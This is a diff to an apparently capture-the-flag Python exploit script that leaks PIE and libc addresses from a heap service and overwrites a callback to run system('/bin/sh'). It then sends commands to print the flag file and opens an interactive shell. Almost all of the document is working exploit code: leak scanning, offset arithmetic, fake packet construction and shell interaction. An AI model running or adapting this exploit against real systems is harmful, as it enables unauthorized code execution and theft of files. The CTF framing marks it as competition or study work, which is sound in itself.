@@ -102,44 +102,53 @@ def main():
     def align(size):
         t.send("align %d\n" % size); return t.recv_until(PROMPT)
 
-    LEAKN = int(os.environ.get("LEAKN", "220"))
-    half = LEAKN // 2
-    contacts = [register(0x80) for _ in range(half)]
-    chan = assign("A")
-    contacts += [register(0x80) for _ in range(LEAKN - half)]
+    LEAKN = int(os.environ.get("LEAKN", "230"))
+    CHANS = int(os.environ.get("CHANS", "40"))
+    every = max(2, LEAKN // CHANS)
+    contacts = []
+    for i in range(LEAKN):
+        if i % every == every // 2:
+            assign("A")
+        else:
+            contacts.append(register(0x80))
 
     pie = libc = None
+    links = 0
     for cid in contacts:
-        back = audit(cid, -0x200, 0x200)
-        fwd = audit(cid, 0, 0x80)
-        win = back + fwd
-        j = win.find(b"LINK!!")
-        if j < 0: continue
-        if j + 0x20 > len(win): continue
-        v30 = u64(win[j + 0x10:j + 0x18])
-        v38 = u64(win[j + 0x18:j + 0x20])
-        if v30 & 0xfff != (OFF_CALLBACK & 0xfff): continue
-        pie = v30 - OFF_CALLBACK
-        libc = v38 - OFF_WRITE
-        break
+        win = audit(cid, -0x200, 0x200) + audit(cid, 0, 0x80)
+        start = 0
+        while True:
+            j = win.find(b"LINK!!", start)
+            if j < 0: break
+            start = j + 1
+            if j + 0x20 > len(win): continue
+            links += 1
+            v30 = u64(win[j + 0x10:j + 0x18])
+            v38 = u64(win[j + 0x18:j + 0x20])
+            if v30 & 0xfff != (OFF_CALLBACK & 0xfff): continue
+            pie = v30 - OFF_CALLBACK
+            libc = v38 - OFF_WRITE
+            break
+        if pie is not None:
+            break
 
     if pie is None:
-        sys.stderr.write("[!] leak failed (increase LEAKN)\n"); sys.exit(1)
-    sys.stderr.write("[*] pie = %#x\n" % pie)
+        sys.stderr.write("[!] leak failed: saw %d LINK magic(s), none usable "
+                         "(raise LEAKN/CHANS; if 0, likely recv desync)\n" % links)
+        sys.exit(1)
+    sys.stderr.write("[*] pie  = %#x\n" % pie)
     sys.stderr.write("[*] libc = %#x\n" % libc)
     if pie & 0xfff or libc & 0xfff:
         sys.stderr.write("[!] misaligned leak, abort\n"); sys.exit(1)
 
     system = libc + OFF_SYSTEM
-    binsh = libc + OFF_BINSH
-    tgt = pie + TARGET
+    binsh  = libc + OFF_BINSH
+    tgt    = pie + TARGET
 
     U = tgt + 8
     pkt = bytearray(0xf0)
     pkt[0:8] = p64(U)
-
     def greg(off, val): pkt[8 + off:8 + off + 8] = p64(val)
-
     greg(0x68, binsh)
     greg(0xa0, tgt + 0xd00)
     greg(0xa8, system)
@@ -154,17 +163,16 @@ def main():
         calibrate(rid, -0x30, p64(commit_base) + p64(cs))
         release(rid)
         resp = align(SZ)
-        if b'aligned' in resp:
+        if b"aligned" in resp:
             sys.stderr.write("[*] aligned with commitSize=%#x -> wrote packet @ %#x\n" % (cs, tgt))
             got = True
             break
-
     if not got:
         sys.stderr.write("[!] secondary cache align failed\n"); sys.exit(1)
 
     t.send("wake\n")
     time.sleep(0.3)
-    t.send("echo PWNED; id; cat flag* /flag 2>/dev/null; echo DONE\n")
+    t.send("echo PWNED; id; cat flag* /flag* 2>/dev/null; echo DONE\n")
     time.sleep(0.6)
     out = t.recv_until(b"DONE", 3.0)
     sys.stdout.write(out.decode("latin1", "replace"))
@@ -184,7 +192,6 @@ def main():
                 t.send(line)
     except KeyboardInterrupt:
         pass
-
 
 if __name__ == "__main__":
     main()
